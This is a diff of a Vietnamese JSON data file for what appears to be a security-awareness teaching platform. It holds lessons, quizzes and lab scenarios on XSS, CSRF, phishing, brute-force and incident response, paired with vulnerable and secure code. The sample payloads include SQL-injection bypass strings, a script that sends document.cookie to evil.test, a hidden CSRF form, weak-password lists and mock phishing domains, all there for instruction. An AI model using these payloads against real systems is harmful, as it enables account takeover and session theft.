+          "content": "XSS xảy ra khi ứng dụng web hiển thị dữ liệu do người dùng nhập vào HTML bằng innerHTML mà không mã hóa ký tự đặc biệt (<, >, \", '). Trình duyệt nạn nhân không phân biệt được đâu là script của website, đâu là script của kẻ tấn công!",
+          "codeComparison": {
+            "badLabel": "❌ Code Lỗi: Đổ trực tiếp vào innerHTML",
+            "badCode": "// Nếu comment chứa <img src=x onerror='steal()'> → CHẠY MÃ ĐỘC!\ncommentList.innerHTML += '<div>' + userComment + '</div>';",
+            "goodLabel": "✅ Code An toàn: textContent / escapeHtml() + CSP",
+            "goodCode": "// Biến < thành &lt;, > thành &gt; → Hiển thị chữ thuần vô hại\ncommentList.innerHTML += '<div>' + escapeHtml(userComment) + '</div>';\n// Kèm Header: Content-Security-Policy: default-src 'self'"
+          }
+        },
+        {
+          "heading": "2. Cross-Site Request Forgery (CSRF) & Sự khác biệt với XSS",
+          "content": "Trong khi XSS nhắm vào niềm tin của NGƯỜI DÙNG đối với website (chạy script trong trang), CSRF nhắm vào niềm tin của WEBSITE đối với trình duyệt người dùng (trình duyệt tự động đính kèm Session Cookie khi trang web độc hại gửi form POST ngầm).",
+          "bullets": [
+            "Phòng chống CSRF chuẩn: Sinh Anti-CSRF Token ngẫu nhiên gắn vào biểu mẫu/header mà trang web ngoài không thể đọc được.",
+            "Đặt thuộc tính Cookie SameSite=Strict hoặc SameSite=Lax để trình duyệt không gửi kèm cookie trong yêu cầu xuyên trang trái phép."
+          ]
+        }
+      ],
+      "caseStudy": {
+        "title": "Sâu mạng Samy Worm trên MySpace (1 triệu tài khoản bị nhiễm trong 20 giờ)",
+        "story": "Một lỗ hổng Stored XSS trên trang hồ sơ cá nhân cho phép mã JavaScript tự sao chép mỗi khi có người ghé thăm hồ sơ, biến nó thành một trong những vụ XSS nổi tiếng nhất lịch sử web.",
+        "lessonLearned": "Luôn áp dụng Output Encoding mặc định ở mọi nơi render DOM, gắn HttpOnly cho Cookie phiên và bật CSP."
+      },
+      "miniQuiz": {
+        "question": "Sự kết hợp nào sau đây phòng chống hiệu quả đồng thời cả việc đánh cắp Session Cookie qua XSS và yêu cầu giả mạo CSRF?",
+        "options": [
+          "Output Encoding (escapeHtml) + CSP + Cookie (HttpOnly, SameSite=Strict) + Anti-CSRF Token",
+          "Chỉ ẩn nút Đăng nhập trên thanh điều hướng",
+          "Lưu mật khẩu thẳng vào LocalStorage của trình duyệt",
+          "Đổi đuôi tệp HTML thành PHP"
+        ],
+        "answerIndex": 0,
+        "explanation": "Phòng thủ nhiều lớp kết hợp Output Encoding/CSP/HttpOnly (chống XSS) và Anti-CSRF Token/SameSite (chống CSRF) là chuẩn vàng OWASP."
+      },
+      "practiceLink": "pages/student/student-attack-sim.html?type=XSS",
+      "practiceLabel": "⚔️ Thực hành Khai thác Stored XSS & CSRF Trực tiếp!"
     },
     {
       "id": 8,
@@ -315,7 +724,47 @@
         "Soi URL đích thật trước khi bấm; chữ hiển thị có thể hoàn toàn khác đường dẫn thật.",
         "Cảnh giác giọng điệu đe dọa khẩn cấp ('khóa sau 30 phút') hoặc mồi nhử trúng thưởng."
       ],
-      "example": "Tệp 'Hoa_don_thang12.pdf.exe' thực chất là chương trình thực thi Windows (.exe), không phải file PDF."
+      "example": "Tệp 'Hoa_don_thang12.pdf.exe' thực chất là chương trình thực thi Windows (.exe), không phải file PDF.",
+      "diagram": "assets/images/phishing-bruteforce-diagram.svg",
+      "diagramCaption": "Hình 5.1: 4 Dấu hiệu nhận diện Email Phishing (Header giả, tâm lý khẩn cấp, URL ngụy trang, tệp .pdf.exe) và biện pháp lọc DMARC.",
+      "objectives": [
+        "Thực hiện thành thạo quy trình 5 bước kiểm tra nhanh một Email/SMS/QR đáng ngờ.",
+        "Nhận diện kỹ thuật Typosquatting (m1crosoft, .tk, .xyz) và tệp đính kèm đuôi kép (.pdf.exe).",
+        "Hiểu vai trò kỹ thuật của 3 bản ghi xác thực email DNS: SPF, DKIM và DMARC."
+      ],
+      "sections": [
+        {
+          "heading": "1. Giải phẫu một cuộc tấn công Phishing tinh vi",
+          "content": "Phishing không tấn công vào lỗ hổng phần mềm mà tấn công vào tâm lý con người (Social Engineering): sự sợ hãi ('khóa tài khoản sau 30 phút'), lòng tham ('trúng thưởng iPhone'), hoặc sự tin tưởng cấp trên (giả danh Giảng viên/Giám đốc).",
+          "bullets": [
+            "Bước 1 — Soi địa chỉ gửi thật: Đừng chỉ nhìn Tên hiển thị; luôn nhìn phần tên miền sau ký tự '@' (VD: @tlu.edu.vn khác hoàn toàn @tlu-edu-verify.tk).",
+            "Bước 2 — Soi URL đích thật (Link Inspector): Chữ hiển thị có thể là 'https://vietcombank.com.vn' nhưng thẻ href thật lại trỏ sang 'http://vcb-login.tk'.",
+            "Bước 3 — Kiểm tra tệp đính kèm: Cảnh giác đuôi kép (.pdf.exe, .docx.scr) hoặc file nén đặt mật khẩu né phần mềm diệt virus."
+          ]
+        },
+        {
+          "heading": "2. Lớp phòng thủ kỹ thuật Email: SPF, DKIM & DMARC",
+          "content": "Ở tầng hạ tầng, quản trị viên tổ chức bảo vệ tên miền email bằng bộ 3 bản ghi DNS: SPF (danh sách IP máy chủ được phép gửi mail), DKIM (chữ ký số gắn trong header email), và DMARC với chính sách p=reject (yêu cầu máy chủ nhận từ chối thẳng mọi email giả mạo)."
+        }
+      ],
+      "caseStudy": {
+        "title": "Lừa đảo Quishing (QR Code giả dán đè) và OAuth Phishing",
+        "story": "Gần đây kẻ tấn công dán mã QR giả đè lên áp-phích thông báo hoặc gửi ứng dụng miễn phí đòi quyền OAuth đọc toàn bộ Gmail/Google Drive. Người dùng mất cảnh giác vì không thấy link lạ trực tiếp.",
+        "lessonLearned": "Luôn xem trước URL khi quét mã QR và kiểm tra kỹ danh sách quyền (Scopes) trước khi bấm 'Cho phép' đăng nhập bằng Google/Microsoft."
+      },
+      "miniQuiz": {
+        "question": "Khi nhận một email từ 'IT Support <admin@m1crosoft-edu.com>' báo hộp thư sắp đầy và yêu cầu bấm link đăng nhập trong 15 phút, dấu hiệu kỹ thuật rõ nhất tố cáo đây là Phishing là gì?",
+        "options": [
+          "Kỹ thuật Typosquatting thay chữ 'i' thành số '1' (m1crosoft-edu.com) kết hợp tạo áp lực khẩn cấp",
+          "Email có độ dài dưới 50 từ",
+          "Email gửi vào buổi sáng",
+          "Tiêu đề email có dấu gạch ngang"
+        ],
+        "answerIndex": 0,
+        "explanation": "Typosquatting lợi dụng mắt người đọc lướt nhanh để đánh lừa tên miền chính thống microsoft.com."
+      },
+      "practiceLink": "pages/student/student-security-awareness.html",
+      "practiceLabel": "🛡️ Thực hành Soi Email & Liên kết trên Security Awareness"
     },
     {
       "id": 9,
@@ -330,7 +779,48 @@
         "Giới hạn số lần đăng nhập sai (Rate-Limit / Account Lockout tạm thời theo độ trễ tăng dần).",
         "Ghi nhật ký cảnh báo khi phát hiện hàng loạt yêu cầu đăng nhập thất bại từ cùng một IP."
       ],
-      "example": "Form đăng nhập của SecureLearn mô phỏng khóa tạm 15 giây sau 5 lần nhập sai liên tiếp."
+      "example": "Form đăng nhập của SecureLearn mô phỏng khóa tạm 15 giây sau 5 lần nhập sai liên tiếp.",
+      "diagram": "assets/images/phishing-bruteforce-diagram.svg",
+      "diagramCaption": "Hình 5.2: Cơ chế tấn công Brute-Force tự động và Cổng chặn Rate-Limiting trả mã HTTP 429 Too Many Requests.",
+      "objectives": [
+        "Phân biệt Brute-Force, Dictionary Attack và Credential Stuffing.",
+        "Hiểu cơ chế Rate-Limiting (HTTP 429), khóa tạm lũy tiến (Exponential Backoff) và chống User Enumeration.",
+        "Trực tiếp chạy công cụ Hydra-Sim dò mật khẩu và kiểm chứng cổng Rate-Limit trên Live Lab."
+      ],
+      "sections": [
+        {
+          "heading": "1. Brute-Force vs Credential Stuffing",
+          "content": "Nếu Brute-Force thử lần lượt hàng nghìn mật khẩu từ từ điển vào 1 tài khoản, thì Credential Stuffing còn nguy hiểm hơn: kẻ tấn công lấy danh sách (email, mật khẩu) đã bị lộ từ một website kém bảo mật khác rồi tự động thử đăng nhập vào ngân hàng, email và cổng trường vì thói quen dùng lại 1 mật khẩu của người dùng."
+        },
+        {
+          "heading": "2. Thiết kế Cổng Đăng nhập An toàn",
+          "content": "Một API đăng nhập đạt chuẩn an toàn thông tin cần triển khai đồng thời:",
+          "codeComparison": {
+            "badLabel": "❌ API Đăng nhập dễ bị Brute-Force",
+            "badCode": "app.post('/login', (req, res) => {\n  if (!userExists(req.body.email)) return res.send('Email không tồn tại');\n  // Không giới hạn số lần thử → Công cụ bắn 50 req/giây!\n  return checkPlainPassword(req.body);\n});",
+            "goodLabel": "✅ API Đăng nhập có Rate-Limit & Chống Enumeration",
+            "goodCode": "app.post('/login', rateLimit({ max: 5, windowMs: 60000 }), (req, res) => {\n  if (isTempLocked(req.ip, req.body.email)) return res.status(429).send('Thử lại sau 15 phút');\n  // Thông báo lỗi chung chung + Argon2id + 2FA\n});"
+          }
+        }
+      ],
+      "caseStudy": {
+        "title": "Hậu quả của việc không giới hạn số lần thử mã PIN/OTP",
+        "story": "Một ứng dụng chỉ có mã OTP 4 chữ số (10.000 tổ hợp) nhưng quên đặt Rate-Limit. Kẻ tấn công chỉ mất chưa đầy 90 giây gửi tự động đủ 10.000 yêu cầu để chiếm quyền đặt lại mật khẩu tài khoản bất kỳ.",
+        "lessonLearned": "Mọi endpoint đăng nhập, xác minh OTP và quên mật khẩu đều bắt buộc có Rate-Limiting chặt chẽ và thời hạn hiệu lực ngắn."
+      },
+      "miniQuiz": {
+        "question": "Mã trạng thái HTTP tiêu chuẩn mà máy chủ nên trả về khi một IP gửi quá số lần đăng nhập cho phép (Rate-Limiting) là gì?",
+        "options": [
+          "HTTP 429 Too Many Requests",
+          "HTTP 200 OK",
+          "HTTP 404 Not Found",
+          "HTTP 301 Moved Permanently"
+        ],
+        "answerIndex": 0,
+        "explanation": "HTTP 429 Too Many Requests kèm Header Retry-After báo rõ hệ thống đã kích hoạt giới hạn tốc độ chống Brute-Force."
+      },
+      "practiceLink": "pages/student/student-attack-sim.html?type=Brute-Force",
+      "practiceLabel": "🚀 Chạy Hydra-Sim Dò mật khẩu & Kiểm chứng HTTP 429"
     },
     {
       "id": 10,
@@ -345,7 +835,81 @@
         "Quy trình PICERL: Chuẩn bị → Nhận diện → Cô lập → Diệt trừ → Khôi phục → Rút kinh nghiệm.",
         "Sao lưu dữ liệu 3-2-1 giúp khôi phục hệ thống ngay cả khi bị Ransomware tấn công."
       ],
-      "example": "Khi phát hiện tài khoản bị lộ, bước đầu tiên là Cô lập (đổi mật khẩu, thu hồi phiên, bật 2FA) trước khi kiểm tra nhật ký."
+      "example": "Khi phát hiện tài khoản bị lộ, bước đầu tiên là Cô lập (đổi mật khẩu, thu hồi phiên, bật 2FA) trước khi kiểm tra nhật ký.",
+      "diagram": "assets/images/defense-picerl-diagram.svg",
+      "diagramCaption": "Hình 6.1: Mô hình 5 lớp Phòng thủ Chiều sâu (Defense-in-Depth) và Vòng lặp 6 bước Ứng phó Sự cố PICERL.",
+      "objectives": [
+        "Áp dụng tư duy Phòng thủ Chiều sâu (Defense-in-Depth) và kiến trúc Zero Trust.",
+        "Trình bày chính xác mục tiêu từng bước trong quy trình Ứng phó sự cố 6 bước PICERL.",
+        "Thiết lập chiến lược sao lưu dữ liệu 3-2-1 và checklist bảo vệ hệ thống toàn diện."
+      ],
+      "sections": [
+        {
+          "heading": "1. Phòng thủ Chiều sâu (Defense-in-Depth) & Zero Trust",
+          "content": "Không có lớp bảo vệ đơn lẻ nào là bất khả xâm phạm. Phòng thủ chiều sâu bố trí nhiều hàng rào độc lập (Con người → Mạng/TLS/WAF → Xác thực MFA → Mã nguồn an toàn → Mã hóa & Sao lưu dữ liệu). Nếu một lớp bị vượt qua, lớp kế tiếp vẫn chặn đứng kẻ tấn công."
+        },
+        {
+          "heading": "2. Quy trình Ứng phó Sự cố 6 bước chuẩn SANS (PICERL)",
+          "content": "Khi sự cố xảy ra, sự hoảng loạn và xóa nhầm chứng cứ là sai lầm phổ biến nhất. Quy trình PICERL chuẩn hóa phản ứng theo 6 giai đoạn:",
+          "comparisonTable": {
+            "headers": [
+              "Bước",
+              "Mục tiêu cốt lõi",
+              "Hành động ưu tiên"
+            ],
+            "rows": [
+              [
+                "1. Preparation (Chuẩn bị)",
+                "Sẵn sàng trước khi bị tấn công",
+                "Backup 3-2-1, bật log SIEM, lập đội ứng phó"
+              ],
+              [
+                "2. Identification (Nhận diện)",
+                "Xác nhận sự cố thật & phạm vi",
+                "Kiểm tra cảnh báo, thu thập log gốc"
+              ],
+              [
+                "3. Containment (Cô lập)",
+                "Ngăn lây lan mà giữ nguyên chứng cứ",
+                "Thu hồi phiên, ngắt máy nhiễm khỏi mạng"
+              ],
+              [
+                "4. Eradication (Diệt trừ)",
+                "Loại bỏ tận gốc nguyên nhân",
+                "Vá lỗ hổng code, gỡ mã độc, đổi toàn bộ khóa"
+              ],
+              [
+                "5. Recovery (Khôi phục)",
+                "Đưa hệ thống hoạt động trở lại an toàn",
+                "Phục hồi từ backup sạch, giám sát 72h"
+              ],
+              [
+                "6. Lessons Learned (Rút KN)",
+                "Cải thiện để không tái diễn",
+                "Báo cáo hậu kiểm, cập nhật đào tạo & WAF"
+              ]
+            ]
+          }
+        }
+      ],
+      "caseStudy": {
+        "title": "Quy tắc sao lưu 3-2-1 cứu sống doanh nghiệp trước Ransomware",
+        "story": "3 bản sao dữ liệu, lưu trên 2 loại phương tiện khác nhau, trong đó ít nhất 1 bản nằm ngoại tuyến/khác vị trí (Offline/Immutable Backup). Khi máy chủ bị mã hóa, tổ chức chỉ cần cô lập, vá lỗi và khôi phục bản sạch mà không phải trả tiền chuộc.",
+        "lessonLearned": "Sao lưu ngoại tuyến bất biến (Immutable Backup) là tuyến phòng thủ cuối cùng bảo vệ Tính Sẵn sàng."
+      },
+      "miniQuiz": {
+        "question": "Trong quy trình ứng phó sự cố PICERL, bước nào cần thực hiện NGAY sau khi đã Nhận diện (Identification) một máy chủ bị xâm nhập để tránh lây lan toàn mạng?",
+        "options": [
+          "Cô lập (Containment)",
+          "Rút kinh nghiệm (Lessons Learned)",
+          "Khôi phục (Recovery)",
+          "Đào tạo lại người dùng"
+        ],
+        "answerIndex": 0,
+        "explanation": "Bước Cô lập (Containment) khoanh vùng thiệt hại ngay lập tức trước khi tiến hành Diệt trừ (Eradication) và Khôi phục (Recovery)."
+      },
+      "practiceLink": "pages/student/student-defense-guide.html",
+      "practiceLabel": "🃏 Mở Cẩm nang PICERL, Checklist & Flashcard 3D"
     }
   ],
   "attackScenarios": [
@@ -359,9 +923,18 @@
       "status": "active",
       "summary": "Minh họa cách chuỗi đầu vào độc hại thay đổi logic câu lệnh SQL ghép chuỗi để đăng nhập tài khoản quản trị mà không cần biết mật khẩu.",
       "samplePayloads": [
-        { "label": "Vượt đăng nhập cơ bản", "value": "' OR '1'='1' --" },
-        { "label": "Chiếm quyền tài khoản admin", "value": "admin' --" },
-        { "label": "Đầu vào hợp lệ bình thường", "value": "2551271124@e.tlu.edu.vn" }
+        {
+          "label": "Vượt đăng nhập cơ bản",
+          "value": "' OR '1'='1' --"
+        },
+        {
+          "label": "Chiếm quyền tài khoản admin",
+          "value": "admin' --"
+        },
+        {
+          "label": "Đầu vào hợp lệ bình thường",
+          "value": "2551271124@e.tlu.edu.vn"
+        }
       ],
       "vulnerableCode": "const sql = \"SELECT * FROM users WHERE email='\" + email + \"' AND pass='\" + pass + \"'\";\nconst user = db.query(sql);",
       "secureCode": "const sql = \"SELECT * FROM users WHERE email = ? AND pass_hash = ?\";\nconst user = db.execute(sql, [email, hashPassword(pass)]);",
@@ -432,9 +1005,18 @@
       "status": "active",
       "summary": "Diễn hoạt kịch bản kẻ tấn công gửi email giả mạo với tên miền gần giống (typosquatting) dụ sinh viên nhập mật khẩu và mã OTP.",
       "samplePayloads": [
-        { "label": "Email giả mạo Phòng Đào tạo", "value": "From: daotao@tlu-edu-verify.tk | Link: http://tlu-login-check.tk" },
-        { "label": "Email giả mạo Ngân hàng", "value": "From: security@vcb-alert.xyz | Link: http://vcb-otp-confirm.xyz" },
-        { "label": "Email chính thống nhà trường", "value": "From: daotao@tlu.edu.vn | Link: https://sinhvien.tlu.edu.vn" }
+        {
+          "label": "Email giả mạo Phòng Đào tạo",
+          "value": "From: daotao@tlu-edu-verify.tk | Link: http://tlu-login-check.tk"
+        },
+        {
+          "label": "Email giả mạo Ngân hàng",
+          "value": "From: security@vcb-alert.xyz | Link: http://vcb-otp-confirm.xyz"
+        },
+        {
+          "label": "Email chính thống nhà trường",
+          "value": "From: daotao@tlu.edu.vn | Link: https://sinhvien.tlu.edu.vn"
+        }
       ],
       "vulnerableCode": "// Không cấu hình SPF/DKIM/DMARC cho tên miền\n// Người dùng bấm link vội vàng và dùng SMS OTP thông thường",
       "secureCode": "// DNS Records: SPF + DKIM + DMARC (p=reject)\n// Đào tạo nhận thức + Bắt buộc xác thực FIDO2 / Passkey gắn tên miền",
@@ -505,9 +1087,18 @@
       "status": "active",
       "summary": "Mô phỏng công cụ tự động gửi hàng trăm yêu cầu thử mật khẩu phổ biến vào trang đăng nhập và cơ chế Rate-Limit / khóa tạm bảo vệ.",
       "samplePayloads": [
-        { "label": "Từ điển mật khẩu yếu phổ biến", "value": "123456, password, admin123, qwerty, 12345678" },
-        { "label": "Thử theo năm sinh + tên", "value": "admin2024, admin2025, admin2026" },
-        { "label": "Đăng nhập hợp lệ 1 lần", "value": "Admin@2026! (1 request)" }
+        {
+          "label": "Từ điển mật khẩu yếu phổ biến",
+          "value": "123456, password, admin123, qwerty, 12345678"
+        },
+        {
+          "label": "Thử theo năm sinh + tên",
+          "value": "admin2024, admin2025, admin2026"
+        },
+        {
+          "label": "Đăng nhập hợp lệ 1 lần",
+          "value": "Admin@2026! (1 request)"
+        }
       ],
       "vulnerableCode": "app.post('/login', (req, res) => {\n  // Không giới hạn số lần thử, không độ trễ, cho phép mật khẩu yếu\n  return verifyPassword(req.body);\n});",
       "secureCode": "app.post('/login', rateLimiter({ max: 5, windowMs: 60000 }), (req, res) => {\n  if (isLocked(req.body.email)) return res.status(429).send('Tạm khóa 15 phút');\n  return verifyWithArgon2AndMFA(req.body);\n});",
@@ -566,9 +1157,18 @@
       "status": "active",
       "summary": "Minh họa cách bình luận chứa thẻ <script> bị lưu vào CSDL và tự động chạy trên trình duyệt của mọi sinh viên/giảng viên xem trang.",
       "samplePayloads": [
-        { "label": "Chèn thẻ Script cơ bản", "value": "<script>fetch('https://evil.test/?c='+document.cookie)</script>" },
-        { "label": "Chèn qua sự kiện ảnh lỗi", "value": "<img src=x onerror=\"alert('XSS')\">" },
-        { "label": "Bình luận an toàn bình thường", "value": "Bài giảng rất dễ hiểu, cảm ơn thầy cô!" }
+        {
+          "label": "Chèn thẻ Script cơ bản",
+          "value": "<script>fetch('https://evil.test/?c='+document.cookie)</script>"
+        },
+        {
+          "label": "Chèn qua sự kiện ảnh lỗi",
+          "value": "<img src=x onerror=\"alert('XSS')\">"
+        },
+        {
+          "label": "Bình luận an toàn bình thường",
+          "value": "Bài giảng rất dễ hiểu, cảm ơn thầy cô!"
+        }
       ],
       "vulnerableCode": "// Chèn trực tiếp chuỗi người dùng vào innerHTML:\ncommentBox.innerHTML = comment.content;",
       "secureCode": "// Dùng textContent hoặc escapeHtml() + Header CSP + HttpOnly Cookie:\ncommentBox.textContent = comment.content;\n// Header: Content-Security-Policy: default-src 'self'",
@@ -627,8 +1227,14 @@
       "status": "active",
       "summary": "Minh họa cách một trang web độc hại lợi dụng phiên Cookie đang đăng nhập sẵn của nạn nhân để gửi yêu cầu thay đổi thông tin trái phép.",
       "samplePayloads": [
-        { "label": "Form ẩn tự động gửi POST", "value": "<form action='https://bank.test/transfer' method='POST'>..." },
-        { "label": "Yêu cầu hợp lệ có CSRF Token", "value": "X-CSRF-Token: 9f8a7c6b5d4e3f2a1b0c" }
+        {
+          "label": "Form ẩn tự động gửi POST",
+          "value": "<form action='https://bank.test/transfer' method='POST'>..."
+        },
+        {
+          "label": "Yêu cầu hợp lệ có CSRF Token",
+          "value": "X-CSRF-Token: 9f8a7c6b5d4e3f2a1b0c"
+        }
       ],
       "vulnerableCode": "// Cookie không đặt SameSite và API không kiểm tra Anti-CSRF Token:\napp.post('/account/email', (req, res) => updateEmail(req.session.userId, req.body.email));",
       "secureCode": "// Cookie SameSite=Lax/Strict + Kiểm tra Anti-CSRF Token khớp phiên:\napp.post('/account/email', verifyCsrfToken, (req, res) => updateEmail(req.session.userId, req.body.email));",
@@ -687,8 +1293,14 @@
       "status": "active",
       "summary": "Minh họa nguy cơ đăng nhập qua kết nối HTTP không mã hóa trên Wi-Fi công cộng và cách HTTPS/TLS mã hóa bảo vệ toàn bộ kênh truyền.",
       "samplePayloads": [
-        { "label": "Gói tin HTTP không mã hóa", "value": "POST http://portal.test/login -> user=bach&pass=Student@2026!" },
-        { "label": "Gói tin HTTPS/TLS 1.3 mã hóa", "value": "TLSv1.3 Encrypted Application Data [0x9a4f8c1e...]" }
+        {
+          "label": "Gói tin HTTP không mã hóa",
+          "value": "POST http://portal.test/login -> user=bach&pass=Student@2026!"
+        },
+        {
+          "label": "Gói tin HTTPS/TLS 1.3 mã hóa",
+          "value": "TLSv1.3 Encrypted Application Data [0x9a4f8c1e...]"
+        }
       ],
       "vulnerableCode": "http://portal.example.edu/login (Truyền bản rõ Plaintext, không HSTS)",
       "secureCode": "https://portal.example.edu/login (TLS 1.3 + HSTS max-age=31536000; includeSubDomains)",
@@ -752,7 +1364,12 @@
       "actualUrl": "http://steal-account-2026.xyz/login.php?ref=gift",
       "attachment": "",
       "scenario": "Email thông báo 'trúng thưởng' giá trị lớn không rõ nguồn gốc, hối thúc bấm liên kết và yêu cầu nhập email trường kèm mật khẩu để 'xác minh nhận quà'.",
-      "redFlags": ["Tên miền gửi lạ (.xyz)", "URL đích không khớp chữ hiển thị", "Tạo tâm lý khẩn cấp / mồi nhử trúng thưởng", "Yêu cầu cung cấp mật khẩu"],
+      "redFlags": [
+        "Tên miền gửi lạ (.xyz)",
+        "URL đích không khớp chữ hiển thị",
+        "Tạo tâm lý khẩn cấp / mồi nhử trúng thưởng",
+        "Yêu cầu cung cấp mật khẩu"
+      ],
       "answer": "Nguy hiểm",
       "explanation": "Đây là dấu hiệu lừa đảo (Phishing) kinh điển: không một tổ chức uy tín nào yêu cầu mật khẩu qua email để nhận thưởng, đồng thời liên kết thực tế trỏ về tên miền độc hại."
     },
@@ -770,7 +1387,12 @@
       "actualUrl": "http://vcb-login-verify.tk/auth/otp-input",
       "attachment": "Bien_ban_xac_minh.pdf.exe",
       "scenario": "Email đe dọa khóa tài khoản sau 30 phút, yêu cầu mở tệp đính kèm hoặc bấm link nhập tên đăng nhập, mật khẩu và mã OTP để mở khóa.",
-      "redFlags": ["Tên miền giả mạo (.tk)", "Tệp đính kèm đuôi kép (.pdf.exe)", "Đe dọa khóa tài khoản khẩn cấp", "Yêu cầu mã OTP"],
+      "redFlags": [
+        "Tên miền giả mạo (.tk)",
+        "Tệp đính kèm đuôi kép (.pdf.exe)",
+        "Đe dọa khóa tài khoản khẩn cấp",
+        "Yêu cầu mã OTP"
+      ],
       "answer": "Nguy hiểm",
       "explanation": "Tên miền chính thức là vietcombank.com.vn chứ không phải .tk. Ngoài ra tệp đính kèm '.pdf.exe' là chương trình thực thi chứa nguy cơ mã độc rất cao."
     },
@@ -806,7 +1428,11 @@
       "actualUrl": "https://m1crosoft-support-edu.com/owa-login",
       "attachment": "",
       "scenario": "Email sử dụng kỹ thuật thay chữ 'i' thành số '1' (m1crosoft-support-edu.com), thông báo hộp thư sắp ngưng hoạt động nếu không đăng nhập xác nhận ngay.",
-      "redFlags": ["Typosquatting (m1crosoft thay vì microsoft)", "URL đích không khớp outlook.office.com", "Tạo áp lực mất quyền truy cập email"],
+      "redFlags": [
+        "Typosquatting (m1crosoft thay vì microsoft)",
+        "URL đích không khớp outlook.office.com",
+        "Tạo áp lực mất quyền truy cập email"
+      ],
       "answer": "Nguy hiểm",
       "explanation": "Kẻ tấn công dùng tên miền đánh lừa thị giác 'm1crosoft' (số 1). Khi nghi ngờ thông báo IT, hãy tự gõ địa chỉ trang chủ chính thức hoặc liên hệ trực tiếp bộ phận CNTT."
     },
@@ -824,7 +1450,11 @@
       "actualUrl": "https://bit.ly/de-cuong-attt-2026 (Chuyển hướng ẩn chưa xác minh đích)",
       "attachment": "",
       "scenario": "Nhận tin nhắn từ một địa chỉ Gmail cá nhân lạ tự xưng là bạn cùng lớp, chỉ gửi duy nhất một đường link rút gọn bit.ly không có ngữ cảnh rõ ràng.",
-      "redFlags": ["Email lạ không phải email trường", "Đường link rút gọn che giấu tên miền đích", "Thiếu ngữ cảnh xác thực người gửi"],
+      "redFlags": [
+        "Email lạ không phải email trường",
+        "Đường link rút gọn che giấu tên miền đích",
+        "Thiếu ngữ cảnh xác thực người gửi"
+      ],
       "answer": "Nghi ngờ",
       "explanation": "Link rút gọn chưa chắc đã là mã độc nhưng che giấu hoàn toàn URL đích và đến từ tài khoản lạ. Cần xếp vào mức 'Nghi ngờ' và kiểm tra lại với người gửi qua kênh khác hoặc dùng công cụ giải mã link trước khi mở."
     },
@@ -842,7 +1472,12 @@
       "actualUrl": "http://ho-tro-sv-nhan-tien.top/nap-the-xac-minh",
       "attachment": "",
       "scenario": "Một mã QR lạ được dán đè lên áp-phích thông báo, khi quét mở ra trang HTTP lạ yêu cầu nhập số thẻ ngân hàng và mã CVV để 'nhận tiền hỗ trợ'.",
-      "redFlags": ["Giao thức HTTP không bảo mật", "Tên miền lạ (.top)", "Yêu cầu số thẻ ngân hàng & mã CVV", "Dán đè vật lý bất thường"],
+      "redFlags": [
+        "Giao thức HTTP không bảo mật",
+        "Tên miền lạ (.top)",
+        "Yêu cầu số thẻ ngân hàng & mã CVV",
+        "Dán đè vật lý bất thường"
+      ],
       "answer": "Nguy hiểm",
       "explanation": "Đây là hình thức tấn công Quishing (QR Phishing). Không bao giờ nhập thông tin thẻ ngân hàng/CVV để 'nhận tiền hỗ trợ' qua một trang web lạ."
     },
@@ -878,7 +1513,11 @@
       "actualUrl": "",
       "attachment": "",
       "scenario": "Email dùng tên hiển thị của giảng viên nhưng gửi từ Gmail lạ, nói đang bận họp không nghe máy được và nhờ sinh viên mua gấp mã thẻ cào/quà tặng gửi qua email.",
-      "redFlags": ["Không dùng email công vụ @tlu.edu.vn", "Yêu cầu tài chính / mua thẻ gấp", "Ngăn nạn nhân gọi điện xác minh ('đang họp')"],
+      "redFlags": [
+        "Không dùng email công vụ @tlu.edu.vn",
+        "Yêu cầu tài chính / mua thẻ gấp",
+        "Ngăn nạn nhân gọi điện xác minh ('đang họp')"
+      ],
       "answer": "Nguy hiểm",
       "explanation": "Đây là kịch bản mạo danh lãnh đạo/giảng viên (CEO/Authority Fraud). Luôn xác minh trực tiếp qua số điện thoại quen biết hoặc kênh lớp học chính thức."
     },
@@ -896,7 +1535,10 @@
       "actualUrl": "https://accounts.google.com/o/oauth2/auth?scope=mail.read+drive.full",
       "attachment": "",
       "scenario": "Một công cụ đọc PDF miễn phí xin quyền OAuth 'Đọc toàn bộ Email và chỉnh sửa toàn bộ Google Drive' chỉ để mở 1 tệp PDF.",
-      "redFlags": ["Yêu cầu quyền vượt quá chức năng (Over-privileged OAuth)", "Nguy cơ lộ toàn bộ hộp thư & Drive"],
+      "redFlags": [
+        "Yêu cầu quyền vượt quá chức năng (Over-privileged OAuth)",
+        "Nguy cơ lộ toàn bộ hộp thư & Drive"
+      ],
       "answer": "Nghi ngờ",
       "explanation": "Dù đường dẫn OAuth của Google là thật, ứng dụng bên thứ 3 đang đòi quyền quá mức cần thiết (vi phạm nguyên tắc Đặc quyền tối thiểu). Cần từ chối cấp quyền và kiểm tra kỹ nhà phát triển."
     },
@@ -1360,19 +2002,109 @@
     }
   ],
   "auditLogs": [
-    { "id": 1, "actor": "Quản trị Hệ thống", "role": "admin", "action": "UPDATE_POLICY", "detail": "Kích hoạt Chính sách mật khẩu chuẩn 12 ký tự", "severity": "info", "createdAt": "2026-12-08T08:10:00Z" },
-    { "id": 2, "actor": "Quản trị Hệ thống", "role": "admin", "action": "DISABLE_USER", "detail": "Vô hiệu hóa tài khoản demo khoa.dv@e.tlu.edu.vn", "severity": "warning", "createdAt": "2026-12-08T10:00:00Z" },
-    { "id": 3, "actor": "TS. Nguyễn Quang Minh", "role": "teacher", "action": "GRADE_SUBMISSION", "detail": "Chấm bài #1 của SV Trần Xuân Bách: 90/100 (Đạt)", "severity": "info", "createdAt": "2026-12-09T09:15:00Z" },
-    { "id": 4, "actor": "Hệ thống Bảo vệ", "role": "system", "action": "RATE_LIMIT_TEST", "detail": "Chặn mô phỏng 5 lần đăng nhập sai liên tiếp (Anti Brute-Force)", "severity": "danger", "createdAt": "2026-12-10T14:22:00Z" },
-    { "id": 5, "actor": "ThS. Lê Thu Hương", "role": "teacher", "action": "PUBLISH_SCENARIO", "detail": "Xuất bản kịch bản Stored XSS chèn mã đánh cắp Cookie", "severity": "info", "createdAt": "2026-12-11T09:30:00Z" },
-    { "id": 6, "actor": "TRẦN XUÂN BÁCH", "role": "student", "action": "SUBMIT_LAB", "detail": "Nộp báo cáo thực hành SQL Injection & Phòng thủ", "severity": "info", "createdAt": "2026-12-11T16:40:00Z" }
+    {
+      "id": 1,
+      "actor": "Quản trị Hệ thống",
+      "role": "admin",
+      "action": "UPDATE_POLICY",
+      "detail": "Kích hoạt Chính sách mật khẩu chuẩn 12 ký tự",
+      "severity": "info",
+      "createdAt": "2026-12-08T08:10:00Z"
